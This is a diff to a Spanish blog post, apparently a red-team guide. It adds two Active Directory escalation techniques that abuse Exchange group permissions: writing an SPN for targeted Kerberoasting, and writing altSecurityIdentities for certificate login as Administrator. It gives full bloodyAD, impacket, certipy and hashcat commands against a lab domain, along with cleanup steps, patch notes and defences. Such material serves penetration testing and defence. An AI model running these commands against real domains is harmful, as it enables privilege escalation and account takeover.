@@ -9,9 +9,6 @@ actualizado: 2026-12-09
 resumen: "Cómo Exchange recibe permisos muy amplios en AD al instalarse. Seis técnicas que permiten escalada de privilegios a Domain Admin, y su estado tras los parches: por qué funciona, explotación manual, detección y defensa."
 tags: [Active Directory, Kerberos, Escalada de privilegios, DCSync, Exchange]
 publicadas: 1
-proximamente:
-  - "Técnica 5: Public-Information y SPN (Kerberoasting dirigido)"
-  - "Técnica 6: Public-Information y altSecurityIdentities"
 ---
 
 En **Active Directory**, cuando hablamos de **Exchange** (normalmente **Microsoft Exchange Server** o su versión en la nube, **Exchange Online**) es la plataforma de correo electrónico, calendario y colaboración de *Microsoft* que se apoya directamente en Active Directory para funcionar.
@@ -369,3 +366,144 @@ Remove-ADGroupMember -Identity DnsAdmins -Members $USR -Confirm:$false
 ### Notas del parche
 
 Mitigado en las CU de junio de 2019 (reejecutar /PrepareAD deniega o elimina esas ACE).
+
+## Técnica 5: Public-Information -> SPN -> Kerberoasting
+
+`Exchange Enterprise Servers` (EES) y `Exchange Trusted Subsystem` (ETS) tienen `WriteProperty` sobre el property set **Public-Information**, y ese conjunto incluye el atributo `servicePrincipalName`. Las ACE están tanto en el objeto dominio como en **AdminSDHolder**, asi que alcanza incluso a las cuentas privilegiadas protegidas.
+
+### Identificación
+
+En la kali con impacket dacledit:
+
+- ACE de ETS sobre el objeto dominio
+
+```bash
+impacket-dacledit -action read -principal "Exchange Trusted Subsystem" -target-dn "DC=exchlab,DC=local" "exchlab.local/svc-help:Summer2026!" -dc-ip 10.10.20.10
+```
+
+- ACE de ETS sobre AdminSDHolder
+
+```bash
+impacket-dacledit -action read -principal "Exchange Trusted Subsystem" -target-dn "CN=AdminSDHolder,CN=System,DC=exchlab,DC=local" "exchlab.local/svc-help:Summer2026!" -dc-ip 10.10.20.10
+```
+
+En la salida busca un ACE `ACCESS_ALLOWED_OBJECT` con **WriteProperty** y **Object type**: `e48d0154-...(Public-Information)`. Si -principal con el nombre no resuelve, usa el SID del grupo obteniendolo con `nxc ldap ... --groups`.
+
+En BloodHound CE (reciente), buscar arista WriteSPN desde **EXCHANGE TRUSTED SUBSYSTEM** / **EXCHANGE ENTERPRISE SERVERS** hacia cuentas del dominio, es justo esta capacidad (escribir el SPN → kerberoasting dirigido).
+
+### Explotación
+
+1. Añadir un *SPN* a la cuenta objetivo, para ello necesitas el WriteProp de **EES**/**ETS**
+
+```bash
+bloodyAD -u $USR -p $PASS -d $DOMAIN --host $DC_IP set object "CN=AdminObjetivo,..." servicePrincipalName -v "fake/roast1"
+```
+
+2. Pedir el TGS y volcarlo
+
+```bash
+impacket-GetUserSPNs "$DOMAIN/$USR:$PASS" -dc-ip $DC_IP -request-user AdminObjetivo -outputfile tgs.hash
+```
+
+3. Crackear offline
+
+```bash
+hashcat -m 13100 tgs.hash rockyou.txt
+```
+
+Si es posible fuerza RC4 (etype 23), ya que esos tickets se crackean mucho más rápido que los AES.
+
+### Limpieza
+
+Borrar los *SPN* que hemos añadido.
+
+```bash
+bloodyAD -u $USR -p $PASS -d $DOMAIN --host $DC_IP set object "CN=AdminObjetivo,..." servicePrincipalName -v ""
+``` 
+
+### Notas del parche
+
+Fue mitigado en las CU de junio de 2019 (/PrepareAD deniega/elimina las ACE). La defensa de fondo es contraseñas largas y aleatorias en las cuentas sensibles, de esta forma, aunque alguien escriba el *SPN*, una password fuerte no se craquea.
+
+## Técnica 6: Public-Information -> altSecurityIdentities
+
+Similar a la técnica 5, donde **EES** y **ETS** tienen `WriteProperty` sobre el property set Public-Information, que además del SPN incluye `altSecurityIdentities`. Este atributo sirve para mapear un certificado a una cuenta. Si se puede escribir sobre una cuenta privilegiada, se asocia un certificado controlado por el atacante y luego iniciar sesión como dicha cuenta via PKINIT.
+
+Para ello es necesario, que el dominio use logon con smart card o tenga CAs en el contenedor NTAuth (PKINIT). También, controlar un certificado con su clave privada, emitida por una CA de confianza del bosque. Finalmente, ser miembro de **ETS** o **EES**.
+
+### Identificación
+
+1. Confirmación de escritura sobre `altSecurityIdentities` al igual que en la técnica 5.
+
+- ACE de ETS sobre el objeto dominio
+
+```bash
+impacket-dacledit -action read -principal "Exchange Trusted Subsystem" -target-dn "DC=exchlab,DC=local" "exchlab.local/svc-help:Summer2026!" -dc-ip 10.10.20.10
+```
+
+- ACE de ETS sobre AdminSDHolder
+
+```bash
+impacket-dacledit -action read -principal "Exchange Trusted Subsystem" -target-dn "CN=AdminSDHolder,CN=System,DC=exchlab,DC=local" "exchlab.local/svc-help:Summer2026!" -dc-ip 10.10.20.10
+```
+
+2. Validación de la PKI operativa (CA en NTAuth + plantilla que se pueda enrolar).
+
+```bash
+certipy find -u svc-help@exchlab.local -p 'Summer2026!' -dc-ip 10.10.20.10 -stdout
+```
+
+Busca en la salida: que hay una CA empresarial y que su certificado está en el almacén NTAuth (es lo que habilita PKINIT), y al menos una plantilla enrolable que permita Client Authentication (la User por defecto sirve). Añade -vulnerable para que destaque plantillas abusables.
+
+3. ¿Algo ya mapeado en cuentas sensibles? (y si EES/ETS pueden escribirlo)
+
+- En linux:
+
+```bash
+ldapsearch -x -H ldap://10.10.20.10 -D 'svc-help@exchlab.local' -w 'Summer2026!' -b "DC=exchlab,DC=local" "(samaccountname=da-admin)" altSecurityIdentities
+```
+
+- En Windows:
+
+```powershell
+Get-ADUser da-admin -Properties altSecurityIdentities | Select-Object -Expand altSecurityIdentities
+```
+
+### Explotación
+
+Los formatos de mapeo (de más débil a más fuerte, relevante por KB5014754) son del tipo:
+
+```
+X509:<I>DC=local,DC=lab,CN=LAB-CA<S>CN=testuser   ← issuer + subject (débil)
+X509:<SKI>b2a4...                                  ← Subject Key Identifier
+X509:<SHA1-PUKEY>9f3b...                           ← hash de la clave pública (fuerte)
+X509:<I>...<SR>0a1b...                             ← issuer + número de serie invertido (fuerte)
+```
+
+1. Escribir el mapeo con **WriteProp** de **EES**/**ETS**
+
+```bash
+bloodyAD -u $USR -p $PASS -d $DOMAIN --host $DC_IP set object "CN=Administrator,CN=Users,$DOMAIN_DN" altSecurityIdentities -v "X509:<I>DC=local,DC=lab,CN=LAB-CA<S>CN=attacker"
+```
+
+2. Autenticarte como la cuenta objetivo con tu cert (PKINIT → TGT) y sacar su hash
+
+```bash
+certipy auth -pfx attacker.pfx -username administrator -domain $DOMAIN -dc-ip $DC_IP
+```
+
+### Limpieza
+
+Borrar el mapeo que añadiste
+
+```bash
+bloodyAD -u $USR -p $PASS -d $DOMAIN --host $DC_IP set object "CN=Administrator,CN=Users,$DOMAIN_DN" altSecurityIdentities -v ""
+```
+
+Y deshacer la pertenencia a ETS/EES en caso de haberse añadido.
+
+### Notas del parche
+
+No esta parcheado actualmente ya que Exchange debería desplegarse en modo Split Permissions.Ahora bien, como viaja sobre las mismas ACE de Public-Information que la técnica 5, el /PrepareAD de junio de 2019 que deniega esas ACE también la corta. 
+
+Por encima de todo eso, KB5014754 (mapeos «fuertes») cambia el juego: desde el enforcement de 2025, un mapeo débil (issuer+subject, UPN) ya no vale para autenticar, así que esta vía exige un mapeo fuerte y un certificado con el SID. Comprueba en qué modo están los DC (StrongCertificateBindingEnforcement).
